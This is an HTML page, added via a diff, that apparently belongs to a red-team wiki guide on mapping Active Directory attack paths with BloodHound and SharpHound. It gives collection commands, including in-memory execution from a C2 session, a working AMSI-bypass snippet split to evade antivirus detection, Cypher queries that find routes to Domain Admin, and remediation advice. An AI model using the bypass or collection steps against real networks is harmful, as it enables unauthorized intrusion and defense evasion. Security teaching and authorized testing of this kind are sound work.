@@ -1,0 +1,277 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Active Directory BloodHound Analysis | risks.dev</title>
+<meta name="description" content="Use BloodHound and SharpHound (or AzureHound) to enumerate Active Directory relationships and graph attack paths from a compromised user to Domain...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-active-directory-bloodhound-analysis">
+<meta property="og:title" content="Performing Active Directory BloodHound Analysis | risks.dev">
+<meta property="og:description" content="Use BloodHound and SharpHound (or AzureHound) to enumerate Active Directory relationships and graph attack paths from a compromised user to Domain...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-active-directory-bloodhound-analysis">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Performing Active Directory BloodHound Analysis</h1>
+<p class="lead">Use BloodHound and SharpHound (or AzureHound) to enumerate Active Directory relationships and graph attack paths from a compromised user to Domain Admin. Use when performing AD red-team reconnaissance, mapping privilege-escalation chains from group memberships, ACLs, and trusts, or auditing AD for exploitable misconfigurations.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-step-1-data-collection-with-sharphound">Step 1: Data Collection with SharpHound</a></li><li><a href="#s-step-2-import-data-into-bloodhound">Step 2: Import Data into BloodHound</a></li><li><a href="#s-step-3-attack-path-analysis">Step 3: Attack Path Analysis</a></li><li><a href="#s-step-4-common-attack-paths">Step 4: Common Attack Paths</a></li><li><a href="#s-step-5-remediation-recommendations">Step 5: Remediation Recommendations</a></li><li><a href="#s-references">References</a></li></ul></details>
+<h2 id="s-overview">Overview</h2>
+<p>BloodHound is an open-source Active Directory reconnaissance tool that uses graph theory to reveal hidden relationships, attack paths, and privilege escalation opportunities within AD environments. By collecting data with SharpHound (or AzureHound for Azure AD), BloodHound visualizes how an attacker can escalate from a low-privilege user to Domain Admin through chains of misconfigurations, group memberships, ACL abuses, and trust relationships. MITRE ATT&amp;CK classifies BloodHound as software S0521.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When conducting security assessments that involve performing active directory bloodhound analysis</li>
+<li>When following incident response procedures for related security events</li>
+<li>When performing scheduled security testing or auditing activities</li>
+<li>When validating security controls through hands-on testing</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Initial foothold on a domain-joined Windows system (or valid domain credentials)</li>
+<li>BloodHound CE (Community Edition) or BloodHound Legacy 4.x installed</li>
+<li>SharpHound collector (C# binary or PowerShell module)</li>
+<li>Neo4j database (Legacy) or PostgreSQL (CE)</li>
+<li>Network access to domain controllers (LDAP TCP/389, LDAPS TCP/636)</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Technique ID</th>
+<th>Name</th>
+<th>Tactic</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>T1087.002</td>
+<td>Account Discovery: Domain Account</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1069.002</td>
+<td>Permission Groups Discovery: Domain Groups</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1018</td>
+<td>Remote System Discovery</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1482</td>
+<td>Domain Trust Discovery</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1615</td>
+<td>Group Policy Discovery</td>
+<td>Discovery</td>
+</tr>
+<tr>
+<td>T1069.001</td>
+<td>Permission Groups Discovery: Local Groups</td>
+<td>Discovery</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-step-1-data-collection-with-sharphound">Step 1: Data Collection with SharpHound</h2>
+<h3 id="s-sharphound-exe-preferred-for-opsec">SharpHound.exe (Preferred for OPSEC)</h3>
+<pre tabindex="0"><code># Collect all data types (Users, Groups, Computers, Sessions, ACLs, Trusts, GPOs)
+.\SharpHound.exe -c All --outputdirectory C:\Temp --zipfilename bloodhound_data.zip
+
+# Stealth mode - collect only structure data (no session enumeration)
+.\SharpHound.exe -c DCOnly --outputdirectory C:\Temp
+
+# Collect with specific domain and credentials
+.\SharpHound.exe -c All -d corp.local --ldapusername svc_enum --ldappassword Password123
+
+# Loop collection - collect sessions over time for better coverage
+.\SharpHound.exe -c Session --loop --loopduration 02:00:00 --loopinterval 00:05:00
+
+# Collect from Havoc C2 Demon session (in-memory)
+dotnet inline-execute /tools/SharpHound.exe -c All --memcache --outputdirectory C:\Temp</code></pre>
+<h3 id="s-invoke-bloodhound-powershell">Invoke-BloodHound (PowerShell)</h3>
+<pre tabindex="0"><code># Import and run
+Import-Module .\SharpHound.ps1
+Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\Temp -ZipFileName bh.zip
+
+# AMSI bypass before loading (if needed) — strings split to avoid AV signature matching
+$t = 'System.Management.Automation.Am' + 'siUtils'
+[Ref].Assembly.GetType($t).GetField(('am' + 'siInitFailed'),'NonPublic,Static').SetValue($null,$true)</code></pre>
+<h3 id="s-azurehound-azure-ad">AzureHound (Azure AD)</h3>
+<pre tabindex="0"><code># Collect Azure AD data
+azurehound list -t &lt;tenant-id&gt; --refresh-token &lt;token&gt; -o azure_data.json
+
+# Or using AzureHound PowerShell
+Import-Module .\AzureHound.ps1
+Invoke-AzureHound</code></pre>
+<h2 id="s-step-2-import-data-into-bloodhound">Step 2: Import Data into BloodHound</h2>
+<h3 id="s-bloodhound-ce-v5">BloodHound CE (v5+)</h3>
+<pre tabindex="0"><code># Start BloodHound CE with Docker
+curl -L https://ghst.ly/getbhce | docker compose -f - up
+
+# Access web interface at https://localhost:8080
+# Default credentials: admin / bloodhound
+# Upload ZIP file via GUI: Upload Data &gt; Select File</code></pre>
+<h3 id="s-bloodhound-legacy">BloodHound Legacy</h3>
+<pre tabindex="0"><code># Start Neo4j
+sudo neo4j start
+# Access Neo4j at http://localhost:7474 (default neo4j:neo4j)
+
+# Start BloodHound GUI
+./BloodHound --no-sandbox
+
+# Drag and drop ZIP file into BloodHound GUI</code></pre>
+<h2 id="s-step-3-attack-path-analysis">Step 3: Attack Path Analysis</h2>
+<h3 id="s-pre-built-queries-most-critical">Pre-Built Queries (Most Critical)</h3>
+<pre tabindex="0"><code>-- Find all Domain Admins
+MATCH (n:Group) WHERE n.name =~ '(?i).*domain admins.*' RETURN n
+
+-- Shortest path from owned user to Domain Admin
+MATCH p=shortestPath((u:User {owned:true})-[*1..]-&gt;(g:Group {name:'DOMAIN ADMINS@CORP.LOCAL'}))
+RETURN p
+
+-- Find Kerberoastable users with path to DA
+MATCH (u:User {hasspn:true})
+MATCH p=shortestPath((u)-[*1..]-&gt;(g:Group {name:'DOMAIN ADMINS@CORP.LOCAL'}))
+RETURN p
+
+-- Find AS-REP Roastable users
+MATCH (u:User {dontreqpreauth:true}) RETURN u.name, u.displayname
+
+-- Users with DCSync rights
+MATCH p=(n1)-[:MemberOf|GetChanges*1..]-&gt;(u:Domain)
+MATCH p2=(n1)-[:MemberOf|GetChangesAll*1..]-&gt;(u)
+RETURN n1.name
+
+-- Find computers where Domain Users are local admin
+MATCH p=(m:Group {name:'DOMAIN USERS@CORP.LOCAL'})-[:AdminTo]-&gt;(c:Computer) RETURN p
+
+-- Find unconstrained delegation computers
+MATCH (c:Computer {unconstraineddelegation:true}) RETURN c.name
+
+-- Find constrained delegation abuse paths
+MATCH (u) WHERE u.allowedtodelegate IS NOT NULL RETURN u.name, u.allowedtodelegate
+
+-- GPO abuse paths
+MATCH p=(g:GPO)-[r:GpLink]-&gt;(ou:OU)-[r2:Contains*1..]-&gt;(c:Computer)
+RETURN p LIMIT 50
+
+-- Find all sessions on high-value targets
+MATCH (c:Computer)-[:HasSession]-&gt;(u:User)-[:MemberOf*1..]-&gt;(g:Group {highvalue:true})
+RETURN c.name, u.name, g.name</code></pre>
+<h3 id="s-custom-cypher-queries">Custom Cypher Queries</h3>
+<pre tabindex="0"><code>-- Find users with GenericAll on other users (password reset path)
+MATCH p=(u1:User)-[:GenericAll]-&gt;(u2:User) RETURN u1.name, u2.name
+
+-- Find WriteDACL paths (ACL abuse)
+MATCH p=(n)-[:WriteDacl]-&gt;(m) WHERE n&lt;&gt;m RETURN p LIMIT 50
+
+-- Find AddMember rights to privileged groups
+MATCH p=(n)-[:AddMember]-&gt;(g:Group {highvalue:true}) RETURN n.name, g.name
+
+-- Map trust relationships
+MATCH p=(d1:Domain)-[:TrustedBy]-&gt;(d2:Domain) RETURN d1.name, d2.name
+
+-- Find service accounts with admin access
+MATCH (u:User {hasspn:true})-[:AdminTo]-&gt;(c:Computer) RETURN u.name, c.name</code></pre>
+<h2 id="s-step-4-common-attack-paths">Step 4: Common Attack Paths</h2>
+<h3 id="s-path-1-kerberoasting-to-da">Path 1: Kerberoasting to DA</h3>
+<pre tabindex="0"><code>User (owned) -&gt; Kerberoastable SVC Account -&gt; Crack Hash -&gt; SVC is AdminTo Server -&gt;
+Server HasSession DA -&gt; Steal Token -&gt; Domain Admin</code></pre>
+<h3 id="s-path-2-acl-abuse-chain">Path 2: ACL Abuse Chain</h3>
+<pre tabindex="0"><code>User (owned) -&gt; GenericAll on User2 -&gt; Reset Password -&gt; User2 MemberOf -&gt;
+IT Admins -&gt; AdminTo DC -&gt; Domain Admin</code></pre>
+<h3 id="s-path-3-unconstrained-delegation">Path 3: Unconstrained Delegation</h3>
+<pre tabindex="0"><code>User (owned) -&gt; AdminTo Server (Unconstrained Delegation) -&gt;
+Coerce DC Auth (PrinterBug/PetitPotam) -&gt; Capture TGT -&gt; DCSync</code></pre>
+<h3 id="s-path-4-gpo-abuse">Path 4: GPO Abuse</h3>
+<pre tabindex="0"><code>User (owned) -&gt; GenericWrite on GPO -&gt; Modify GPO -&gt; Scheduled Task on OU Computers -&gt;
+Code Execution as SYSTEM</code></pre>
+<h2 id="s-step-5-remediation-recommendations">Step 5: Remediation Recommendations</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Finding</th>
+<th>Risk</th>
+<th>Remediation</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Kerberoastable DA</td>
+<td>Critical</td>
+<td>Use gMSA, rotate passwords, AES-only</td>
+</tr>
+<tr>
+<td>Unconstrained Delegation</td>
+<td>Critical</td>
+<td>Migrate to constrained/RBCD delegation</td>
+</tr>
+<tr>
+<td>Domain Users local admin</td>
+<td>High</td>
+<td>Remove DA from local admin, use LAPS</td>
+</tr>
+<tr>
+<td>Excessive ACL permissions</td>
+<td>High</td>
+<td>Audit and reduce GenericAll/WriteDACL</td>
+</tr>
+<tr>
+<td>Stale admin sessions</td>
+<td>Medium</td>
+<td>Implement session cleanup, restrict RDP</td>
+</tr>
+<tr>
+<td>Cross-domain trust abuse</td>
+<td>High</td>
+<td>Review trust direction and SID filtering</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-references">References</h2>
+<ul>
+<li>BloodHound GitHub: <a href="https://github.com/BloodHoundAD/BloodHound" rel="nofollow noopener">https://github.com/BloodHoundAD/BloodHound</a></li>
+<li>BloodHound CE: <a href="https://github.com/SpecterOps/BloodHound" rel="nofollow noopener">https://github.com/SpecterOps/BloodHound</a></li>
+<li>SharpHound: <a href="https://github.com/BloodHoundAD/SharpHound" rel="nofollow noopener">https://github.com/BloodHoundAD/SharpHound</a></li>
+<li>MITRE ATT&amp;CK S0521: <a href="https://attack.mitre.org/software/S0521/" rel="nofollow noopener">https://attack.mitre.org/software/S0521/</a></li>
+<li>SpecterOps BloodHound Documentation: <a href="https://bloodhound.readthedocs.io/" rel="nofollow noopener">https://bloodhound.readthedocs.io/</a></li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-active-directory-bloodhound-analysis</code></li>
+<li>MITRE ATT&amp;CK: T1595, T1190, T1059, T1078, T1068</li>
+<li>NIST CSF: ID.RA-01, GV.OV-02, DE.AE-07</li>
+<li><a href="/skills/performing-active-directory-bloodhound-analysis/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/mapping-attack-paths-with-bloodhound-ce">Mapping Attack Paths with BloodHound CE</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-cloud-asset-inventory-with-cartography">Performing Cloud Asset Inventory with Cartography</a></li><li><a href="/wiki/guides/conducting-internal-reconnaissance-with-bloodhound-ce">Conducting Internal Reconnaissance with BloodHound CE</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-active-directory-penetration-test">Performing Active Directory Penetration Test</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-active-directory-vulnerability-assessment">Performing Active Directory Vulnerability Assessment</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
